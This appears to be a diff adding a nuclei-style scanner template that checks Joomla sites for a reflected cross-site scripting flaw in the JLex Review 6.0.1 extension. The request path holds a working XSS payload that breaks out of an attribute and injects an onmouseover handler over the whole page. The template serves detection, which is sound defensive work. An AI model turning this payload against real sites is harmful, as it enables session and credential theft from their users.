@@ -1,0 +1,31 @@
+id: joomla-jlex-xss
+name: Joomla JLex Review 6.0.1 - Cross-Site Scripting
+author: r3Y3r53
+severity: medium
+description: The attacker can send to victim a link containing a malicious URL in an email or instant message can perform a wide variety of actions, such as stealing the victim's session token or login credentials.
+tags:
+- joomla
+- xss
+- vuln
+- nuclei
+references:
+- https://www.exploitalert.com/view-details.html?id=39732
+- https://www.exploit-db.com/exploits/51645
+- https://extensions.joomla.org/extension/jlex-review/
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /?review_id=1&itwed%22onmouseover=%22confirm(document.domain)%22style=%22position:absolute%3bwidth:100%25%3bheight:100%25%3btop:0%3bleft:0%3b%22b7yzn=1
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <a href="/?itwed"onmouseover="confirm(document.domain)"style=
+    - jlex-review
+  - type: status
+    status:
+    - 200
